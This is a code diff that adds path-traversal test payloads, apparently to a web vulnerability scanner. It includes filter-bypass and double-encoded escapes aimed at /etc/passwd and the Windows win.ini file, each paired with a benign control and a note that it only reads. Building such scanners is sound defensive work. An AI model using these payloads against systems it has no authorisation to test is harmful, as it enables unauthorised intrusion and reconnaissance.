@@ -141,6 +141,26 @@ var Payloads = []Payload{
 		Value: `/etc/passwd`, Control: `passwd`,
 		Why: "an absolute path to the same world-readable file, for a parameter used as a whole path; read only. The control is a bare name that stays in the intended directory",
 	},
+	{
+		ID: "traversal.strip", Module: "active_path_traversal", In: InQuery,
+		Value: `....//....//....//....//....//....//....//....//etc/passwd`, Control: `etc/passwd`,
+		Why: "the same escape to the same world-readable file, written so that a filter which deletes \"../\" once leaves \"../\" behind; read only. The control has no escape",
+	},
+	{
+		ID: "traversal.dblenc", Module: "active_path_traversal", In: InQuery,
+		Value: `%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd`, Control: `etc%2fpasswd`,
+		Why: "the same escape percent-encoded once more (it reaches the app as %2e%2e%2f), for an app that checks for \"..\" and then decodes again; read only. The control has no escape",
+	},
+	{
+		ID: "traversal.win.rel", Module: "active_path_traversal", In: InQuery,
+		Value: `..\..\..\..\..\..\..\..\windows\win.ini`, Control: `windows\win.ini`,
+		Why: "parent-directory escapes, with Windows separators, to win.ini: a world-readable file every Windows install has, holding only legacy font and extension settings; read only. The control has no escape",
+	},
+	{
+		ID: "traversal.win.abs", Module: "active_path_traversal", In: InQuery,
+		Value: `C:\Windows\win.ini`, Control: `win.ini`,
+		Why: "an absolute Windows path to the same file, for a parameter used as a whole path; read only. The control is a bare name that stays in the intended directory",
+	},
 	// OS command injection: every payload runs only `echo` with a shell-arithmetic marker; the
 	// control is the same with another multiplier. No file is read, nothing written, no delay.
 	{
